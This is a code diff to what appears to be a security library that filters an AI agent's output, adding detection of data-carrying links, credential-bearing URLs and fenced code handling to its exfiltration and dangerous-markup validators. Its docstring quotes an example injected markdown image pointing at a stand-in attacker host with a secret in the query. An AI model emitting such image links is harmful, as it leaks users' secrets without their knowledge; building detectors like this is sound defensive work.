@@ -813,6 +813,73 @@ def _md_images(text: str) -> tuple[list[str], list[str]]:
     return dests, refs
 
 
+_LINE = re.compile(r"([^\r\n]*)(\r\n|\r|\n|$)")
+# Up to 3 spaces, or more after a blank line (a fence in a list item, or indented code).
+_FENCE_OPEN = re.compile(r"( *)(`{3,}(?=[^`]*\Z)|~{3,})")
+_FENCE_LIKE = re.compile(r"```|~~~")
+# A line that may start an HTML block, or open a <style> whose CSS runs on through the code
+# a renderer writes after it (code is HTML-escaped, but CSS needs no "<").
+_FENCE_STOP = re.compile(r"\s*<|.*<style", re.IGNORECASE)
+# A table's delimiter row (|---|:--:|): the rows after it, up to a blank line, are the table's.
+_TABLE_RULE = re.compile(r" {0,3}\|?(?:[ \t]*:?-+:?[ \t]*\|)+(?:[ \t]*:?-+:?[ \t]*)?")
+
+
+def _outside_fences(text: str) -> str:
+    """``text`` with the bodies of fenced code blocks blanked: a renderer shows them as code,
+    so markup there fetches and runs nothing.
+
+    Only a block every CommonMark renderer reads as code is blanked, which fails closed. Its
+    opener has up to 3 spaces before it, or more after a blank line, where it is in a list
+    item or indented code: code either way. Every body line is blank or indented as far as
+    the opener (a line indented less ends the list item the block may be in). The closer is
+    the opener's run, alone, indented as far (an unclosed fence is text to some renderers).
+    Body lines with a shorter run of the opener's character, or the other character's, are
+    code to all of them (nested examples). Any other line with a fence run, outside or inside
+    a block, may open or close a fence where this scan does not and shift every block after
+    it, so nothing from there on is blanked. Nor is anything after a _FENCE_STOP line (in an
+    HTML block a fence line is raw HTML) or a fence right after a table's row, which a renderer
+    may read as one more row."""
+    out: list[str] = []
+    pos, opener, indent, start, prev = 0, "", 0, -1, ""
+    table = False
+    for m in _LINE.finditer(text):
+        line = m[1]
+        table = bool(line.strip(" \t")) and (table or bool(_TABLE_RULE.fullmatch(line)))
+        if opener:
+            if line.strip(" \t"):
+                lead = len(line) - len(line.lstrip(" "))
+                run = line.strip(" \t")
+                if lead < indent:
+                    break
+                if run == opener and lead <= max(indent, 3):
+                    out += (text[pos:start], re.sub(r"[^\r\n]", " ", text[start : m.start()]))
+                    pos, opener = m.start(), ""
+                elif run.startswith(opener) and lead <= max(indent, 3):
+                    break  # a longer run closes it in CommonMark, not in every renderer
+        elif (
+            (f := _FENCE_OPEN.match(line))
+            and (len(f[1]) <= 3 or not prev.strip(" \t"))
+            and not (table and "|" in prev)
+        ):
+            opener, indent, start = f[2], len(f[1]), m.end()
+        elif _FENCE_LIKE.search(line) or _FENCE_STOP.match(line):
+            break
+        prev = line
+        if not m[2]:
+            break
+    return "".join(out) + text[pos:]
+
+
+# A query or fragment value that is encoded data: base64 (upper, lower and digits) or hex.
+# One click sends it, like a credential: ?d=c2VjcmV0LWNvZGU. Ids in links are short
+# (?v=dQw4w9WgXcQ) or in the path; so is a single-page app's route in the fragment (#/Users/x,
+# #!/x), whose segments are checked no more than a path's.
+_LINK_DATA = re.compile(
+    r"(?:[?&;=]|#(?!!?/))(?:(?=[\w+/-]*\d)(?=[\w+/-]*[A-Z])(?=[\w+/-]*[a-z])[\w+/-]{12,}"
+    r"|(?=[0-9a-fA-F]*\d)(?=[0-9a-fA-F]*[a-fA-F])[0-9a-fA-F]{16,})(?![\w+/-])"
+)
+
+
 def _host_allowed(host: str, allowed: Sequence[str]) -> bool:
     from agentsec.sandbox.validators import _host_matches
 
@@ -828,7 +895,9 @@ class ExfilLinkValidator:
     Markdown/HTML images are auto-fetched by many chat UIs, so an injected
     ``![x](https://attacker/?d=<secret>)`` leaks with zero user interaction.
     Any URL to a host outside ``allowed_hosts`` is reported. Images are always
-    treated as violations; plain links honour ``links_action``.
+    treated as violations; plain links honour ``links_action``, except that a link carrying
+    a credential gets ``action``: one click sends it. Markup in a fenced code block is shown
+    as code, so its URLs are links, not images.
     """
 
     name = "exfil_link"
@@ -845,7 +914,7 @@ class ExfilLinkValidator:
         self.links_action = links_action or action
 
     def _external_urls(self, text: str) -> tuple[list[str], list[str]]:
-        images = _fetched_urls(text)
+        images = _fetched_urls(_outside_fences(text))
         image_set = set(images)
         bad_images = [u for u in images if self._bad_hosts(u)]
         # A link with no host ("//", "https:") cannot reach another host, and sanitize cannot
@@ -948,6 +1017,13 @@ class ExfilLinkValidator:
         except ValueError:  # e.g. a malformed "[...]" host
             return True, None
 
+    def _link_action(self, url: str) -> Action:
+        if self.links_action == Action.WARN and (
+            SecretLeakValidator().check(url) or _LINK_DATA.search(unquote(url))
+        ):
+            return self.action
+        return self.links_action
+
     def check(self, text: str) -> list[Violation]:
         images, links = self._external_urls(text)
 
@@ -955,7 +1031,9 @@ class ExfilLinkValidator:
             return self._bad_hosts(u)[0] or "unparseable host"
 
         out = [Violation(self.name, f"external image URL ({host(u)})", self.action) for u in images]
-        out += [Violation(self.name, f"external URL ({host(u)})", self.links_action) for u in links]
+        out += [
+            Violation(self.name, f"external URL ({host(u)})", self._link_action(u)) for u in links
+        ]
         return out
 
     def sanitize(self, text: str) -> str:
@@ -966,8 +1044,8 @@ class ExfilLinkValidator:
             # violation: OutputGuard's re-check then blocks the answer.
             if not self._host_less(u):
                 text = text.replace(u, "[removed-external-url]")
-        if self.links_action == Action.REDACT:
-            for u in sorted(set(links), key=len, reverse=True):
+        for u in sorted(set(links), key=len, reverse=True):
+            if self._link_action(u) == Action.REDACT:
                 text = text.replace(u, "[removed-external-url]")
         return text
 
@@ -1202,6 +1280,7 @@ class DangerousContentValidator:
     # so href="&#106;avascript:..." runs script: URL schemes are also checked decoded.
     # Tags are not: "&lt;script&gt;" is displayed as text, never parsed as a tag.
     def check(self, text: str) -> list[Violation]:
+        text = _outside_fences(text)  # code in a fenced block is shown, never rendered
         decoded = _unescape(text)
         return [
             Violation(self.name, f"{label} in output", self.action)
@@ -1385,11 +1464,12 @@ class OutputGuard:
         allowed_hosts: Sequence[str] = (),
         protected: Sequence[str] = (),
         dlp: DlpPolicy = DEFAULT_DLP,
+        links_action: Action | None = None,
     ) -> OutputGuard:
         """Reasonable baseline: secrets and PII (under ``dlp``), exfil links, dangerous markup."""
         validators: list[OutputValidator] = [
             DlpValidator(dlp),
-            ExfilLinkValidator(allowed_hosts),
+            ExfilLinkValidator(allowed_hosts, links_action=links_action),
             DangerousContentValidator(),
         ]
         if protected:
